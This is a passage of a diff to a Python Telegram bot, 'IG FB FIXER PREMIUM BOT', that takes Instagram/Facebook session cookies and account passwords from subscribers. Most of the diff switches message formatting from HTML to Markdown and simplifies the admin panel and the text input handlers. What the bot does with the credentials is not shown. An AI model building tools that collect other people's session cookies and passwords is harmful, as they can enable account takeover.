-└ Total Logged Requests: <b>{len(PROCESS_HISTORY)}</b>
+🔄 *Process Status:*
+├ Completed: {completed}
+├ Failed: {failed}
+├ Processing: {processing}
+└ Total: {len(PROCESS_HISTORY)}
 
-⏱️ <b>Server Uptime:</b> <b>{str(datetime.now() - BOT_START_TIME).split('.')[0]}</b>
+⏱️ *Uptime:* {str(datetime.now() - BOT_START_TIME).split('.')[0]}
+
+💾 *Data Storage:*
+├ Admins: {len(ADMIN_USER_IDS)}
+└ Subscriptions: {total_subscriptions}
 """
-    kbd = InlineKeyboardMarkup([[InlineKeyboardButton("🔙 Back to Admin Panel", callback_data="admin_panel")]])
-    if update.callback_query and update.callback_query.message:
-        await update.callback_query.message.edit_text(message, parse_mode='HTML', reply_markup=kbd)
-    else:
-        await reply_to_update(update, message, parse_mode='HTML', reply_markup=kbd)
+    await update.message.reply_text(message, parse_mode='Markdown')
 
 async def broadcast_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
@@ -2855,10 +2618,10 @@ async def broadcast_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
         message_text = " ".join(context.args)
         if not message_text:
             await update.message.reply_text(
-                "📌 <b>Usage:</b>\n"
-                "<code>/broadcast &lt;message&gt;</code>\n\n"
-                "Example: <code>/broadcast Bot is active with new TG Premium features!</code>",
-                parse_mode='HTML'
+                "📌 *Usage:*\n"
+                "/broadcast <message>\n\n"
+                "Example: `/broadcast Bot will be down for maintenance tonight.`",
+                parse_mode='Markdown'
             )
             return
         
@@ -2867,19 +2630,19 @@ async def broadcast_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
         for uid in SUBSCRIPTIONS.keys():
             try:
                 await context.bot.send_message(
-                    chat_id=uid,
-                    text=f"📣 <b>Broadcast Announcement</b>\n\n{message_text}",
-                    parse_mode='HTML'
+                    uid,
+                    f"📣 *Broadcast Message*\n\n{message_text}",
+                    parse_mode='Markdown'
                 )
                 sent_count += 1
-            except Exception:
+            except:
                 pass
         
         await update.message.reply_text(
-            f"✅ <b>Broadcast Sent!</b>\n\n"
-            f"📨 Delivered to: <b>{sent_count}</b> users\n"
-            f"📝 Message: <i>{message_text[:100]}...</i>",
-            parse_mode='HTML'
+            f"✅ *Broadcast Sent!*\n\n"
+            f"📨 Delivered to: {sent_count} users\n"
+            f"📝 Message: {message_text[:100]}{'...' if len(message_text) > 100 else ''}",
+            parse_mode='Markdown'
         )
         
     except Exception as e:
@@ -2984,41 +2747,6 @@ async def remove_admin_command(update: Update, context: ContextTypes.DEFAULT_TYP
     except Exception as e:
         await update.message.reply_text(f"❌ Error: {str(e)}")
 
-# ==================== TEXT INPUT SMART ROUTER ====================
-
-async def handle_text_input(update: Update, context: ContextTypes.DEFAULT_TYPE):
-    user_input = update.message.text.strip() if update.message and update.message.text else ""
-    user_id = str(update.effective_user.id)
-    username = update.effective_user.username or "Unknown"
-    
-    # Auto-detect cookie string format (key=val; key=val) or JSON format
-    is_cookie_format = ('=' in user_input and ';' in user_input) or (user_input.startswith('[') and 'name' in user_input and 'value' in user_input)
-    is_account_format = ('username:' in user_input.lower() and 'password:' in user_input.lower())
-    
-    if context.user_data.get('awaiting_cookie') or is_cookie_format:
-        context.user_data['awaiting_cookie'] = True
-        print(f"📥 [Auto-Detected Cookie Input] From user @{username} (ID: {user_id})")
-        await handle_cookie_input(update, context)
-    elif context.user_data.get('awaiting_account') or is_account_format:
-        context.user_data['awaiting_account'] = True
-        print(f"📥 [Auto-Detected Credential Input] From user @{username} (ID: {user_id})")
-        await handle_account_input(update, context)
-    else:
-        is_admin = update.effective_user.id in ADMIN_USER_IDS
-        keyboard = [
-            [InlineKeyboardButton(f"{bs('Check Status')}", callback_data="status"), InlineKeyboardButton(f"{bs('Send Cookie')}", callback_data="send_cookie")],
-            [InlineKeyboardButton(f"{bs('Send Account')}", callback_data="send_account"), InlineKeyboardButton(f"{bs('Help Guide')}", callback_data="help")]
-        ]
-        if is_admin:
-            keyboard.append([InlineKeyboardButton(f"{bs('Admin Panel')}", callback_data="admin_panel")])
-            
-        await update.message.reply_text(
-            f"{pe('bolt')} <b>{bs('IG FB FIXER PREMIUM BOT')}</b> {pe('fire')}\n\n"
-            f"{bs('Please select an option from the menu below or send a command like /help.')}",
-            parse_mode='HTML',
-            reply_markup=InlineKeyboardMarkup(keyboard)
-        )
-
 # ==================== BUTTON CALLBACK HANDLERS ====================
 
 async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -3038,68 +2766,38 @@ async def button_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await help_command(update, context)
     elif data == "admin_panel" and user_id in ADMIN_USER_IDS:
         await admin_panel(update, context)
-    elif data == "stats" and user_id in ADMIN_USER_IDS:
-        await stats_command(update, context)
-    elif data == "list_users" and user_id in ADMIN_USER_IDS:
-        await list_users_command(update, context)
-    elif data == "pending" and user_id in ADMIN_USER_IDS:
-        await list_users_command(update, context)
-    elif data == "broadcast" and user_id in ADMIN_USER_IDS:
-        await query.message.reply_text(
-            f"{pe('pin')} <b>{bs('Send broadcast message using command')}:</b>\n<code>/broadcast &lt;your_message&gt;</code>",
-            parse_mode='HTML'
-        )
-    elif data == "back_to_main":
-        await start(update, context)
 
 async def admin_panel(update: Update, context: ContextTypes.DEFAULT_TYPE):
     user_id = update.effective_user.id
     
     if user_id not in ADMIN_USER_IDS:
-        await update.message.reply_text(f"{pe('stop')} {bs('You do not have permission to use this command.')}")
+        await update.message.reply_text("⛔ You don't have permission to use this command.")
         return
     
     keyboard = [
-        [InlineKeyboardButton(f"{bs('Statistics')}", callback_data="stats"), InlineKeyboardButton(f"{bs('List Users')}", callback_data="list_users")],
-        [InlineKeyboardButton(f"{bs('Pending Approvals')}", callback_data="pending"), InlineKeyboardButton(f"{bs('Broadcast')}", callback_data="broadcast")],
-        [InlineKeyboardButton(f"{bs('Back to Main')}", callback_data="back_to_main")]
+        [InlineKeyboardButton("📊 Statistics", callback_data="stats")],
+        [InlineKeyboardButton("👥 List Users", callback_data="list_users")],
+        [InlineKeyboardButton("⏳ Pending Approvals", callback_data="pending")],
+        [InlineKeyboardButton("📢 Broadcast", callback_data="broadcast")],
+        [InlineKeyboardButton("🔄 Back to Main", callback_data="back_to_main")]
     ]
     reply_markup = InlineKeyboardMarkup(keyboard)
     
-    panel_html = (
-        f"{pe('crown')} <b>{bs('Admin Panel')} - {bs(BOT_NAME)}</b>\n\n"
-        f"{bs('Welcome to the admin control dashboard. Select an option below:')}"
+    await update.callback_query.message.edit_text(
+        f"⚙️ *Admin Panel - {BOT_NAME}*\n\n"
+        f"Welcome to the admin dashboard. Select an option below:",
+        parse_mode='Markdown',
+        reply_markup=reply_markup
     )
-
-    if update.callback_query and update.callback_query.message:
-        await update.callback_query.message.edit_text(
-            panel_html,
-            parse_mode='HTML',
-            reply_markup=reply_markup
-        )
-    else:
-        await update.message.reply_text(
-            panel_html,
-            parse_mode='HTML',
-            reply_markup=reply_markup
-        )
 
 # ==================== MAIN BOT SETUP ====================
 
 def main():
-    global MAIN_LOOP
     # Load data
     load_data()
     
     # Create bot application
     application = Application.builder().token(BOT_TOKEN).build()
-    
-    # Save main event loop reference for thread-safe Telegram message edits
-    try:
-        MAIN_LOOP = asyncio.get_running_loop()
-    except RuntimeError:
-        MAIN_LOOP = asyncio.new_event_loop()
-        asyncio.set_event_loop(MAIN_LOOP)
     
     # Add command handlers
     application.add_handler(CommandHandler("start", start))
@@ -3107,9 +2805,8 @@ def main():
     application.add_handler(CommandHandler("status", status_command))
     application.add_handler(CommandHandler("send_cookie", send_cookie_command))
     application.add_handler(CommandHandler("send_account", send_account_command))
-    
-    # Single smart text input router
-    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_text_input))
+    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_cookie_input))
+    application.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, handle_account_input))
     
     # Admin commands
     application.add_handler(CommandHandler("approve", approve_command))
@@ -3125,11 +2822,11 @@ def main():
     application.add_error_handler(error_handler)
     
     # Start the bot
-    print(f"🤖 {BOT_NAME} v3.0 (TG Premium + Queue Engine) is starting...")
+    print(f"🤖 {BOT_NAME} is starting...")
     print(f"👑 Owner: {BOT_OWNER_USERNAME}")
     print(f"📊 Admins: {len(ADMIN_USER_IDS)}")
     print(f"📋 Active Subscriptions: {len(SUBSCRIPTIONS)}")
-    print(f"⚡️ High-Concurrency Workers: {MAX_CONCURRENT_WORKERS}")
+    print(f"⏳ Pending Approvals: {len(PENDING_APPROVALS)}")
     print("Bot is running. Press Ctrl+C to stop.")
     
     application.run_polling(allowed_updates=Update.ALL_TYPES)
